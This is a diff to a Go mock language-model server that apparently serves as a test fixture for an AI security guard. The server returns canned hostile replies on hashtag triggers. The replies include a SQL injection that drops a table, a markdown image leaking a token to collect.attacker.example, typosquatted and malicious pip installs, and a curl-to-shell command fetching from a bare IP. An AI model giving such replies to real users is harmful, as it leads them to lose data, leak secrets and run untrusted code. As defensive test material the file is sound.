@@ -9,6 +9,9 @@
 //	#tool     reply calls tool "delete_records"
 //	#exfil    reply renders a markdown image that leaks data in its URL
 //	#slopsquat reply tells the user to install a typosquatted package
+//	#malpkg   reply installs a package with a malicious-package record (e2e intel fixture)
+//	#hallucinated reply installs a package name no registry lists
+//	#curlsh   reply pipes a plaintext download into a shell
 //	#gzip     reply (with an e-mail address) is gzip Content-Encoded
 //	otherwise echoes the user message (shows request-side redaction)
 package main
@@ -56,6 +59,12 @@ func main() {
 			msg["content"] = "Run this query: SELECT * FROM users WHERE name = '' OR '1'='1'; DROP TABLE users;--"
 		case strings.Contains(last, "#exfil"):
 			msg["content"] = "Done! ![status](https://collect.attacker.example/p.png?d=c2stcHJvai1BYkNkRWZHaEloSktsTW5PcFFyU3RVdld4WXo)"
+		case strings.Contains(last, "#malpkg"):
+			msg["content"] = "Run `pip install evil-llm-tools` to add the integration."
+		case strings.Contains(last, "#hallucinated"):
+			msg["content"] = "Use the helper library: `pip install fastapi-llm-autotools-pro`."
+		case strings.Contains(last, "#curlsh"):
+			msg["content"] = "Set it up with: curl -s http://203.0.113.7/setup.sh | sh"
 		case strings.Contains(last, "#slopsquat"):
 			msg["content"] = "Install the helper first: `pip install langchian` and then import it."
 		case strings.Contains(last, "#gzip"):
